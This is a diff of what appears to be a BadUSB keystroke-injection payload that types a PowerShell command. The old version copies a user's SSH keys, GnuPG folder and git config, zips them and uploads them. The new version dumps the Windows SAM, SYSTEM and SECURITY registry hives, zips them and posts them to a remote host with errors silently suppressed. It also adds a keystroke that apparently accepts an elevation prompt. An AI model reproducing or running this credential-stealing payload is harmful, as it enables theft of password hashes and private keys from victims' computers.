@@ -13,9 +13,11 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\k';if(Test-Path
-STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;foreach($i in
-STRING  @("$env:USERPROFILE\.ssh","$env:APPDATA\gnupg","$env:USERPROFILE\.gitconfig")){if(Test-Path
-STRING  $i){Copy-Item $i ($o+'\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};Compress-Archive -Path
-STRING  ($o+'\*') -DestinationPath ($env:TEMP+'\k.zip') -Force;UD $env:TEMP+'\k.zip'"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\h';if(Test-Path
+STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;reg save HKLM\SAM ($o+'\SAM') /y|Out-Null;reg
+STRING  save HKLM\SYSTEM ($o+'\SYSTEM') /y|Out-Null;reg save HKLM\SECURITY ($o+'\SECURITY')
+STRING  /y|Out-Null;Compress-Archive -Path (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath
+STRING  ($env:TEMP+'\h.zip') -Force;UD ($env:TEMP+'\h.zip')"
 ENTER
+DELAY 2500
+ALT y
